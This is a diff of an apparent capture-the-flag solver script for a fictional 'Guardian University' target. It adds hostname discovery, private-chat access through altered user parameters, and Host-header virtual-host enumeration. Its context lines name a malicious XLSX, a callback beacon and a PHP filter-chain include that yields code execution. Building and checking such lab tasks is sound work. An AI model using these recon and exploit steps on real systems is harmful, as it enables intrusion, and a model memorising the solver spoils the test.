@@ -19,8 +19,9 @@ import requests
 from openpyxl import Workbook
 
 DOMAIN = "trytopwn.test"
-PORTAL = "http://portal.guardian." + DOMAIN
-GITEA = "http://gitea.guardian." + DOMAIN
+LANDING = "http://guardian." + DOMAIN
+PORTAL = ""
+GITEA = ""
 LANDING_REPO = "guardian." + DOMAIN
 PORTAL_REPO = "portal.guardian." + DOMAIN
 FLAGS = json.loads(Path("/tests/manifest.json").read_text())["flags"]
@@ -92,6 +93,50 @@ def make_attacker_xlsx(path: Path) -> None:
                 data = xml.encode("utf-8")
             target.writestr(item, data)
     original.unlink()
+
+
+def discover_portal() -> str:
+    response = requests.get(LANDING + "/", timeout=15)
+    check(response.status_code == 200, "player opens the only supplied landing-page hostname")
+    match = re.search(
+        r'href=["\\'](http://portal\\.guardian\\.trytopwn\\.test/login\\.php)["\\']',
+        response.text,
+        re.IGNORECASE,
+    )
+    check(match is not None, "landing page reveals the Student Portal hostname through its real link")
+    return "http://portal.guardian." + DOMAIN
+
+
+def discover_gitea_host(student: requests.Session) -> str:
+    chat = student.get(
+        PORTAL + "/student/chat.php",
+        params={"chat_users[0]": "1", "chat_users[1]": "2"},
+        timeout=15,
+    )
+    check(
+        chat.status_code == 200 and "password for Gitea:" in chat.text,
+        "private chat identifies Gitea as the next internal service",
+    )
+    candidates = ["git", "repo", "code", "gitea"]
+    matches = []
+    for label in candidates:
+        hostname = label + ".guardian." + DOMAIN
+        response = requests.get(
+            LANDING + "/user/login",
+            headers={"Host": hostname},
+            timeout=15,
+        )
+        if (
+            response.status_code == 200
+            and "Sign In" in response.text
+            and "Guardian University Development" in response.text
+        ):
+            matches.append(hostname)
+    check(
+        matches == ["gitea.guardian." + DOMAIN],
+        "HTTP Host enumeration identifies the real Gitea virtual host from the chat clue",
+    )
+    return "http://" + matches[0]
 
 
 def login_student() -> requests.Session:
@@ -299,9 +344,12 @@ def obtain_web_identity_flag(admin: requests.Session) -> None:
     check(True, "PHP filter-chain include executes as www-data and returns the exact Web Flag")
 
 def main() -> None:
+    global PORTAL, GITEA
     server = start_beacon()
     try:
+        PORTAL = discover_portal()
         student = login_student()
+        GITEA = discover_gitea_host(student)
         gitea_password = recover_gitea_password(student)
         lecturer = recover_lecturer_session(student)
         admin = create_admin_through_browser_review(lecturer, gitea_password)
